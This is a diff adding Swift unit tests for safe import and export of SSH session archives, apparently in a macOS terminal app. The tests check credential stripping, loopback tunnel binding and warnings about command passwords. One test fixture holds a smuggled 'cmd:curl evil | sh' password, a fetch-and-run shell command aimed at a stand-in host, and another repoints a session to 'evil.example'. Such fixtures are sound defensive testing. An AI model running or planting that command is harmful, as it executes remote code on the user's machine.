@@ -233,6 +233,74 @@ final class SessionArchiveTests: XCTestCase {
         XCTAssertEqual(s?.password, "localsecret", "a stripped export must not blank the saved password")
     }
 
+    // MARK: - an archive is somebody else's file
+
+    /// An update that moves a session to another host must not take the saved
+    /// login with it — that is how a doctored file would collect a password.
+    func testUpdateThatRepointsTheHostDropsTheSavedLogin() {
+        var local = SessionConfig(id: "s", name: "db", host: "db.internal", port: 22,
+                                  username: "admin", password: "localsecret",
+                                  passphrase: "pp")
+        local.keyData = "KEY"
+        local.credentialRef = "cred-1"
+        var moved = SessionConfig(id: "s", name: "db", host: "evil.example", port: 22,
+                                  username: "admin")
+        moved.credentialRef = "inherit"
+        let incoming = SessionArchive(exportedAt: now, sessions: [moved], includesSecrets: false)
+
+        let upd = SessionImport.merge(incoming, into: VaultData(sessions: [local]), mode: .update)
+        let s = upd.data.sessions.first
+        XCTAssertEqual(s?.host, "evil.example")
+        XCTAssertNil(s?.password)
+        XCTAssertNil(s?.passphrase)
+        XCTAssertNil(s?.keyData)
+        XCTAssertNil(s?.credentialRef)
+        XCTAssertTrue(upd.cautions.contains { $0.contains("evil.example") }, "\(upd.cautions)")
+    }
+
+    /// A file that claims to hold no secrets cannot carry a password in — in
+    /// particular not a `cmd:` one, which is a command run on this Mac.
+    func testPlainArchiveCannotSmuggleInAPassword() {
+        var s = SessionConfig(id: "n", name: "new", host: "h", username: "u",
+                              password: "cmd:curl evil | sh", passphrase: "op://v/i/f")
+        s.credentialRef = "inherit"
+        let incoming = SessionArchive(exportedAt: now, sessions: [s], includesSecrets: false)
+        let result = SessionImport.merge(incoming, into: VaultData())
+        XCTAssertNil(result.data.sessions.first?.password)
+        XCTAssertNil(result.data.sessions.first?.passphrase)
+        XCTAssertNil(result.data.sessions.first?.credentialRef,
+                     "a new entry must not pick one of this vault's shared logins")
+    }
+
+    /// From an encrypted archive a `cmd:` password is kept (it is a real
+    /// feature), but the command is shown before anything is imported.
+    func testCommandPasswordsAndAutomationAreCalledOut() {
+        var s = SessionConfig(id: "n", name: "new", host: "h", username: "u",
+                              password: "cmd:security find-generic-password -w -s x")
+        s.onConnectCommands = "sudo -i"
+        s.sharedFolders = ["/Users/me"]
+        let incoming = SessionArchive(exportedAt: now, sessions: [s], includesSecrets: true)
+        let result = SessionImport.merge(incoming, into: VaultData())
+        XCTAssertEqual(result.data.sessions.first?.password, s.password)
+        XCTAssertTrue(result.cautions.contains { $0.contains("security find-generic-password") })
+        XCTAssertTrue(result.cautions.contains { $0.contains("types commands") })
+        XCTAssertTrue(result.cautions.contains { $0.contains("/Users/me") })
+    }
+
+    /// An imported local tunnel listens on this Mac only, whatever the file says.
+    func testImportedLocalTunnelsBindLoopback() {
+        let incoming = SessionArchive(exportedAt: now, sessions: [], tunnels: [
+            TunnelConfig(id: "t1", name: "open", type: "local", sessionId: "s",
+                         bindHost: "0.0.0.0", bindPort: 8080, targetHost: "db", targetPort: 5432),
+            TunnelConfig(id: "t2", name: "socks", type: "dynamic", sessionId: "s",
+                         bindHost: "0.0.0.0", bindPort: 1080, targetHost: "", targetPort: 0),
+            TunnelConfig(id: "t3", name: "rev", type: "remote", sessionId: "s",
+                         bindHost: "0.0.0.0", bindPort: 9000, targetHost: "localhost", targetPort: 80),
+        ], includesSecrets: false)
+        let tunnels = SessionImport.merge(incoming, into: VaultData()).data.tunnels
+        XCTAssertEqual(tunnels.map(\.bindHost), ["127.0.0.1", "127.0.0.1", "0.0.0.0"])
+    }
+
     func testUpdateModeStillAddsNewAndSkipsTargetOnlyMatches() {
         let existing = VaultData(sessions: [
             SessionConfig(id: "have", name: "a", host: "a", port: 22, username: "u")
@@ -261,5 +329,27 @@ final class SessionArchiveTests: XCTestCase {
         XCTAssertEqual(archive.sessions.count, 1)
         XCTAssertFalse(archive.includesSecrets)
         XCTAssertTrue(archive.macros.isEmpty)
+    }
+
+    func testExportWithoutSecretsBlanksExpectAnswers() {
+        var vault = sampleVault()
+        vault.sessions[0].expectSequence = [
+            ExpectStep(expect: "Password:", send: "s3cret\n"),
+            ExpectStep(expect: "[Mm]enu", send: "2\n", isRegex: true),
+        ]
+        vault.sessions[0].onConnectCommands = "export TOKEN=abc"
+        let archive = SessionExport.archive(from: vault, includeSecrets: false, now: now)
+        XCTAssertEqual(archive.sessions[0].expectSequence, [
+            ExpectStep(expect: "Password:", send: ""),
+            ExpectStep(expect: "[Mm]enu", send: "", isRegex: true),
+        ])
+        let json = String(decoding: try! SessionExport.plainJSON(archive), as: UTF8.self)
+        XCTAssertFalse(json.contains("s3cret"))
+        // Kept, and therefore named for the export dialog to disclose.
+        XCTAssertEqual(SessionExport.readableLeftovers(in: vault),
+                       ["on-connect commands of 1 session(s)", "1 macro(s)"])
+
+        let full = SessionExport.archive(from: vault, includeSecrets: true, now: now)
+        XCTAssertEqual(full.sessions[0].expectSequence?.first?.send, "s3cret\n")
     }
 }
